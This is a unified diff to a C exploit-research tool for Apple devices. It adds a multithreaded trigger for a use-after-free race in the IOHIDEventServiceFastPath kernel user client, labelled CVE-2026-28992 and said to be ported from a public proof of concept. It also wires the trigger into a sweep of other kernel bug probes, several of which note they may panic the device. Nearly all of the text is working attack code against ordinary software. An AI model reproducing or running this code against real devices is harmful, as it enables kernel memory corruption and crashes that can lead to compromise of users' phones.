@@ -12,6 +12,7 @@
 #include <sys/sysctl.h>
 #include <fcntl.h>
 #include <pthread.h>
+#include <sched.h>
 #include <stdint.h>
 #include <stdbool.h>
 #include <stdio.h>
@@ -2899,6 +2900,192 @@ static void iohid_leak_probe(void)
     log_line("[i] iohid: done svcs=%d keyhits=%d\n", svc_total, key_hits);
 }
 
+// ===== CVE-2026-28992: IOHIDEventServiceFastPathUserClient lifecycle race =====
+// sel2 copyEvent bypasses the per-userclient command gate entirely; sel1
+// close / sel0 open run gated but mutate shared provider client state
+// outside the per-connection IOLock that sel2 holds. Ported from
+// 0xjohnnydev UAFPoc ViewController (Johnny Franks, iOS 18.7.x A12/A17).
+// May panic - placed before ipopt.
+static const char kHidfpGateXML[] =
+    "<dict>"
+    "<key>FastPathHasEntitlement</key><true/>"
+    "<key>FastPathMotionEventEntitlement</key><true/>"
+    "</dict>";
+
+static kern_return_t hidfp_gate(io_connect_t c)
+{
+    uint64_t scalar = 0;
+    return IOConnectCallMethod(c, 0, &scalar, 1,
+        kHidfpGateXML, sizeof(kHidfpGateXML), NULL, NULL, NULL, NULL);
+}
+
+static volatile int hidfp_stop;
+static volatile unsigned long hidfp_rd_iters, hidfp_life_cycles,
+    hidfp_churn_iters, hidfp_term_iters, hidfp_anomalies;
+
+static void *hidfp_reader(void *arg)
+{
+    io_connect_t c = (io_connect_t)(uintptr_t)arg;
+    uint64_t in[2] = { 0, 1 };
+    uint8_t out[256];
+    while (!hidfp_stop) {
+        size_t osz = sizeof(out);
+        memset(out, 0, sizeof(out));
+        kern_return_t kr = IOConnectCallMethod(c, 2, in, 2,
+            NULL, 0, NULL, NULL, out, &osz);
+        hidfp_rd_iters++;
+        if (kr != KERN_SUCCESS && kr != 0xE00002CD && kr != 0xE00002BC
+            && kr != 0xE00002BE && kr != 0xE00002C2 && kr != 0xE00002C5
+            && (kr & 0xFFFF0000) != 0x10000000) {
+            hidfp_anomalies++;
+        }
+        if ((hidfp_rd_iters & 0x3F) == 0) sched_yield();
+    }
+    return NULL;
+}
+
+static void *hidfp_lifecycle(void *arg)
+{
+    io_connect_t c = (io_connect_t)(uintptr_t)arg;
+    uint64_t s = 0;
+    while (!hidfp_stop) {
+        IOConnectCallMethod(c, 1, &s, 1, NULL, 0, NULL, NULL, NULL, NULL);
+        hidfp_gate(c);
+        hidfp_life_cycles++;
+    }
+    return NULL;
+}
+
+static void *hidfp_churn(void *arg)
+{
+    io_connect_t c = (io_connect_t)(uintptr_t)arg;
+    uint64_t s = 0;
+    while (!hidfp_stop) {
+        IOConnectCallMethod(c, 1, &s, 1, NULL, 0, NULL, NULL, NULL, NULL);
+        hidfp_gate(c);
+        hidfp_churn_iters++;
+        if ((hidfp_churn_iters & 0x1F) == 0) sched_yield();
+    }
+    return NULL;
+}
+
+static void *hidfp_termrace(void *arg)
+{
+    io_service_t svc = (io_service_t)(uintptr_t)arg;
+    while (!hidfp_stop) {
+        io_connect_t c = MACH_PORT_NULL;
+        if (IOServiceOpen(svc, mach_task_self(), 2, &c) == KERN_SUCCESS
+            && c != MACH_PORT_NULL) {
+            if (hidfp_gate(c) == KERN_SUCCESS) {
+                mach_port_destroy(mach_task_self(), c);
+                hidfp_term_iters++;
+            } else {
+                IOServiceClose(c);
+            }
+        }
+    }
+    return NULL;
+}
+
+static void hidfp_uaf_probe(void)
+{
+    log_line("[i] hidfp: CVE-2026-28992 FastPath lifecycle race start\n");
+    io_iterator_t it = IO_OBJECT_NULL;
+    if (IOServiceGetMatchingServices(kIOMainPortDefault,
+            IOServiceMatching("IOHIDEventService"), &it) != KERN_SUCCESS) {
+        sum_line("hidfp: no IOHIDEventService iter");
+        return;
+    }
+
+    io_connect_t conns[12];
+    io_service_t provider = MACH_PORT_NULL;
+    int nconn = 0;
+    io_object_t e;
+    while ((e = IOIteratorNext(it)) != IO_OBJECT_NULL && nconn == 0) {
+        io_connect_t c0 = MACH_PORT_NULL;
+        if (IOServiceOpen(e, mach_task_self(), 2, &c0) != KERN_SUCCESS
+            || c0 == MACH_PORT_NULL) {
+            IOObjectRelease(e);
+            continue;
+        }
+        if (hidfp_gate(c0) != KERN_SUCCESS) {
+            IOServiceClose(c0);
+            IOObjectRelease(e);
+            continue;
+        }
+        // found a gateable provider; open remaining conns on same service
+        provider = e; /* keep ref: do NOT release */
+        conns[0] = c0;
+        nconn = 1;
+        for (int i = 1; i < 12; i++) {
+            io_connect_t c = MACH_PORT_NULL;
+            if (IOServiceOpen(e, mach_task_self(), 2, &c) == KERN_SUCCESS
+                && c != MACH_PORT_NULL && hidfp_gate(c) == KERN_SUCCESS) {
+                conns[nconn++] = c;
+            } else if (c != MACH_PORT_NULL) {
+                IOServiceClose(c);
+            }
+        }
+        char en[128] = "?";
+        IORegistryEntryGetName(e, en);
+        sum_line("hidfp: provider=%s conns=%d", en, nconn);
+        if (nconn < 4) {
+            // not enough - release and keep scanning
+            for (int i = 0; i < nconn; i++) IOServiceClose(conns[i]);
+            IOObjectRelease(provider);
+            provider = MACH_PORT_NULL;
+            nconn = 0;
+        }
+    }
+    IOObjectRelease(it);
+
+    if (nconn < 4 || provider == MACH_PORT_NULL) {
+        sum_line("hidfp: only %d gated conns - abort", nconn);
+        log_line("[i] hidfp: insufficient conns, done\n");
+        return;
+    }
+
+    hidfp_stop = 0;
+    hidfp_rd_iters = hidfp_life_cycles = hidfp_churn_iters = 0;
+    hidfp_term_iters = hidfp_anomalies = 0;
+
+    pthread_t th[16];
+    int nth = 0;
+    // readers on conn[1..4], lifecycle on conn[0], churn on conn[5..11],
+    // termination storm on provider
+    for (int i = 1; i < nconn && i <= 4; i++)
+        pthread_create(&th[nth++], NULL, hidfp_reader,
+                       (void *)(uintptr_t)conns[i]);
+    pthread_create(&th[nth++], NULL, hidfp_lifecycle,
+                   (void *)(uintptr_t)conns[0]);
+    for (int i = 5; i < nconn; i++)
+        pthread_create(&th[nth++], NULL, hidfp_churn,
+                       (void *)(uintptr_t)conns[i]);
+    pthread_create(&th[nth++], NULL, hidfp_termrace,
+                   (void *)(uintptr_t)provider);
+
+    // ~30s stress window; log progress every 5s
+    for (int t = 0; t < 6 && !hidfp_stop; t++) {
+        sleep(5);
+        sum_line("hidfp: t=%ds rd=%lu life=%lu churn=%lu term=%lu anom=%lu",
+                 (t + 1) * 5, hidfp_rd_iters, hidfp_life_cycles,
+                 hidfp_churn_iters, hidfp_term_iters, hidfp_anomalies);
+    }
+    hidfp_stop = 1;
+    for (int i = 0; i < nth; i++) pthread_join(th[i], NULL);
+
+    for (int i = 0; i < nconn; i++) {
+        uint64_t s = 0;
+        IOConnectCallMethod(conns[i], 1, &s, 1, NULL, 0, NULL, NULL, NULL, NULL);
+        IOServiceClose(conns[i]);
+    }
+    IOObjectRelease(provider);
+    sum_line("hidfp: done rd=%lu life=%lu churn=%lu term=%lu anom=%lu",
+             hidfp_rd_iters, hidfp_life_cycles, hidfp_churn_iters,
+             hidfp_term_iters, hidfp_anomalies);
+    log_line("[i] hidfp: done\n");
+}
+
 // ===== CVE-2026-28819: Skywalk/AppleBCM packet_copy OOB write =====
 // Recon + selector sweep on IOSkywalkInterface / AppleBCMWLAN user clients.
 // The real trigger needs a crafted mbuf/pkt; first find what selectors
@@ -5037,6 +5224,7 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(ane_coreml_probe);  // 43748 CoreML 254-input addchain (iOS18-safe path) - may panic
         SWEEP_PHASE(skywalk_probe);     // 28819 IOSkywalk/BCM user-client recon+selmap - may panic
         SWEEP_PHASE(iohid_leak_probe);  // 28943 IOHID getProperty KVA leak (no panic)
+        SWEEP_PHASE(hidfp_uaf_probe);   // 28992 FastPath sel2/sel1 lifecycle race - may panic
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
         SWEEP_PHASE(ave2_64747_probe);  // 64747 macOS->iOS wire-format create/configure probe
